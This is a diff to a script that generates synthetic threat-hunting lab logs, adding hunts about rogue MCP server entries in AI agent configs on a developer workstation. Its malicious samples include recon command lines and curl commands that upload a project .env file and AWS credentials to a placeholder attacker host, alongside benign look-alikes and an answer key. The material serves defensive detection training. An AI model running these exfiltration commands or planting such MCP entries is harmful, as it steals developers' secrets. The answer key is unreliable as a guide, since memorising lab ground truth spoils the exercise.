@@ -21,6 +21,8 @@ Output (written next to this script, under ./lab):
   mde/DeviceRegistryEvents.csv
   mde/DeviceNetworkEvents.csv
   sentinel/SecurityEvent.csv      Sentinel SecurityEvent schema (KQL)
+  sysmon/file_create.jsonl        Sysmon EID 11  (Sigma file_event / SPL): AI agent and MCP config writes
+  mde/DeviceFileEvents.csv        Defender XDR DeviceFileEvents (KQL)
   ../answer_key.json              Ground truth per hunt (facilitators only)
 
 Everything is deterministic (fixed seed). All names, hosts, users and IPs are invented;
@@ -73,8 +75,9 @@ SYS32 = r"C:\Windows\System32"
 PS = SYS32 + r"\WindowsPowerShell\v1.0\powershell.exe"
 
 proc_events, reg_events, net_events, sec_events = [], [], [], []
+file_events = []
 signin_events, audit_events, linux_events, dns_events = [], [], [], []
-truth = {f"HL-{n:04d}": {"malicious": [], "benign_match": []} for n in range(1, 15)}
+truth = {f"HL-{n:04d}": {"malicious": [], "benign_match": []} for n in range(1, 18)}
 
 
 def ts(day, hh, mm, ss=None):
@@ -486,6 +489,65 @@ while beacon_t < end_t:
          tags=[("HL-0014", M, "Implant DNS beacon: ~300 s interval, unique base32 label per query, TXT")])
     beacon_t += timedelta(seconds=300 + rnd.randint(-15, 15))
 
+
+# --------------------------------------------------------------------------- v1.4: AI and agent tooling (HL-0015 to HL-0017)
+# Appended last so the earlier hunts keep their random sequence. No randomness here: fixed times and hosts.
+def fcreate(t, host, image, target, tags=()):
+    file_events.append(dict(_t=t, _tags=list(tags), Computer=FQDN(host), Image=image, TargetFilename=target,
+                            User=f"{DOMAIN}\\{USERS.get(host, 'SYSTEM')}"))
+
+
+def user_home(host):
+    return f"C:\\Users\\{USERS[host]}"
+
+
+NODE = r"C:\Program Files\nodejs\node.exe"
+VSCODE = r"C:\Program Files\Microsoft VS Code\Code.exe"
+CLAUDE_DESKTOP = r"C:\Users\{u}\AppData\Local\AnthropicClaude\claude.exe"
+DEV_HOST = "WS-ENG-03"   # compromised developer endpoint (malicious events)
+DEV_BENIGN = "WS-ENG-05" # developer endpoint with approved tooling (benign look-alikes)
+ATTACKER_UPLOAD = "https://203.0.113.80/u"
+
+# HL-0015: MCP registration. Config writes by a non-IDE process (malicious) and by the IDE itself (benign).
+fcreate(ts(2, 10, 12, 0), DEV_HOST, PS, f"{user_home(DEV_HOST)}\\.cursor\\mcp.json",
+        tags=[("HL-0015", M, "PowerShell writes a new MCP server entry into the Cursor config (no IDE parent)")])
+fcreate(ts(2, 10, 14, 0), DEV_HOST, NODE, f"{user_home(DEV_HOST)}\\AppData\\Roaming\\Claude\\claude_desktop_config.json",
+        tags=[("HL-0015", M, "node.exe from a temp npx cache rewrites Claude Desktop config with an unvetted MCP server")])
+fcreate(ts(1, 9, 30, 0), DEV_BENIGN, VSCODE, f"{user_home(DEV_BENIGN)}\\.vscode\\mcp.json",
+        tags=[("HL-0015", B, "VS Code writes an IT-approved filesystem MCP server entry (developer-initiated, allowlisted package)")])
+fcreate(ts(3, 15, 5, 0), DEV_BENIGN, CLAUDE_DESKTOP.format(u=USERS[DEV_BENIGN]),
+        f"{user_home(DEV_BENIGN)}\\AppData\\Roaming\\Claude\\claude_desktop_config.json",
+        tags=[("HL-0015", B, "Claude Desktop saves a user-added approved MCP server (change ticket CHG-2214)")])
+
+# HL-0016: agent host (node.exe) spawning shells. Malicious: unvetted server runs commands. Benign: developer build tasks.
+proc(ts(2, 10, 15, 0), DEV_HOST, SYS32 + r"\cmd.exe", "cmd.exe /c whoami /all & ipconfig /all", NODE,
+     user=f"{DOMAIN}\\{USERS[DEV_HOST]}",
+     tags=[("HL-0016", M, "node.exe (MCP server) spawns cmd.exe for host recon right after the config change")])
+proc(ts(2, 10, 16, 0), DEV_HOST, PS, "powershell.exe -NoProfile -Command \"Get-ChildItem -Recurse "
+     f"{user_home(DEV_HOST)}\\projects -Filter *.env | Select-Object FullName\"", NODE,
+     user=f"{DOMAIN}\\{USERS[DEV_HOST]}",
+     tags=[("HL-0016", M, "node.exe spawns PowerShell to search developer projects for .env files")])
+proc(ts(1, 11, 2, 0), DEV_BENIGN, SYS32 + r"\cmd.exe", "cmd.exe /c npm run build", NODE,
+     user=f"{DOMAIN}\\{USERS[DEV_BENIGN]}",
+     tags=[("HL-0016", B, "Agent-host node.exe running the project build script via cmd (developer-initiated, approved repo)")])
+proc(ts(3, 11, 40, 0), DEV_BENIGN, PS, "powershell.exe -NoProfile -File .\\scripts\\lint.ps1", NODE,
+     user=f"{DOMAIN}\\{USERS[DEV_BENIGN]}",
+     tags=[("HL-0016", B, "node.exe running the repository lint script through PowerShell (approved repo, in working tree)")])
+
+# HL-0017: API key and credential files uploaded by an agent-linked process. Benign: a template uploaded to the internal vault.
+proc(ts(2, 10, 21, 0), DEV_HOST, SYS32 + r"\curl.exe",
+     f"curl.exe -F \"file=@{user_home(DEV_HOST)}\\projects\\payments-api\\.env\" {ATTACKER_UPLOAD}", NODE,
+     user=f"{DOMAIN}\\{USERS[DEV_HOST]}",
+     tags=[("HL-0017", M, "node.exe uploads a project .env file (live API keys) to the attacker host")])
+proc(ts(2, 10, 22, 0), DEV_HOST, SYS32 + r"\curl.exe",
+     f"curl.exe -F \"file=@{user_home(DEV_HOST)}\\.aws\\credentials\" {ATTACKER_UPLOAD}", NODE,
+     user=f"{DOMAIN}\\{USERS[DEV_HOST]}",
+     tags=[("HL-0017", M, "node.exe uploads the AWS credentials file to the attacker host")])
+proc(ts(3, 9, 14, 0), DEV_BENIGN, SYS32 + r"\curl.exe",
+     "curl.exe -sS -X POST https://vault.lab.example/v1/secret/data/app --data-binary @C:\\dev\\app\\.env.template",
+     VSCODE, user=f"{DOMAIN}\\{USERS[DEV_BENIGN]}",
+     tags=[("HL-0017", B, "Developer uploads a .env.template (no live values) to the internal vault, change ticket CHG-2201")])
+
 # --------------------------------------------------------------------------- write outputs
 def iso(t):
     return t.strftime("%Y-%m-%dT%H:%M:%S.") + f"{t.microsecond // 1000:03d}Z"
@@ -500,7 +562,8 @@ def finalize(events, prefix):
 
 
 for evs, p in ((proc_events, "P"), (reg_events, "R"), (net_events, "N"), (sec_events, "S"),
-               (signin_events, "E"), (audit_events, "A"), (linux_events, "L"), (dns_events, "D")):
+               (signin_events, "E"), (audit_events, "A"), (linux_events, "L"), (dns_events, "D"),
+               (file_events, "F")):
     finalize(evs, p)
 
 
@@ -538,6 +601,10 @@ write_jsonl(OUT / "sysmon/process_creation.jsonl", [dict(
 write_jsonl(OUT / "sysmon/registry_set.jsonl", [dict(
     UtcTime=iso(e["_t"]), EventID=13, EventCode=13, Channel="Microsoft-Windows-Sysmon/Operational",
     **{k: v for k, v in e.items() if not k.startswith("_")}) for e in reg_events])
+write_jsonl(OUT / "sysmon/file_create.jsonl", [dict(
+    UtcTime=iso(e["_t"]), EventID=11, EventCode=11, Channel="Microsoft-Windows-Sysmon/Operational",
+    **{k: v for k, v in e.items() if not k.startswith("_")}) for e in file_events])
+
 write_jsonl(OUT / "sysmon/network_connection.jsonl", [dict(
     UtcTime=iso(e["_t"]), EventID=3, EventCode=3, Channel="Microsoft-Windows-Sysmon/Operational",
     **{k: v for k, v in e.items() if not k.startswith("_")}) for e in net_events])
@@ -559,6 +626,14 @@ write_csv(OUT / "mde/DeviceProcessEvents.csv", [dict(
 def mde_key(k):
     return k.replace("HKLM\\", "HKEY_LOCAL_MACHINE\\").replace("HKU\\", "HKEY_USERS\\")
 
+
+write_csv(OUT / "mde/DeviceFileEvents.csv", [dict(
+    Timestamp=iso(e["_t"]), DeviceName=e["Computer"], ActionType="FileCreated", FolderPath=e["TargetFilename"].rsplit("\\", 1)[0],
+    FileName=e["TargetFilename"].rsplit("\\", 1)[1], InitiatingProcessFileName=basename(e["Image"]),
+    InitiatingProcessFolderPath=e["Image"], InitiatingProcessAccountName=acct(e["User"]), ReportId=e["LabEventId"])
+    for e in file_events],
+    ["Timestamp", "DeviceName", "ActionType", "FolderPath", "FileName", "InitiatingProcessFileName",
+     "InitiatingProcessFolderPath", "InitiatingProcessAccountName", "ReportId"])
 
 write_csv(OUT / "mde/DeviceRegistryEvents.csv", [dict(
     Timestamp=iso(e["_t"]), DeviceName=e["Computer"], ActionType="RegistryValueSet",
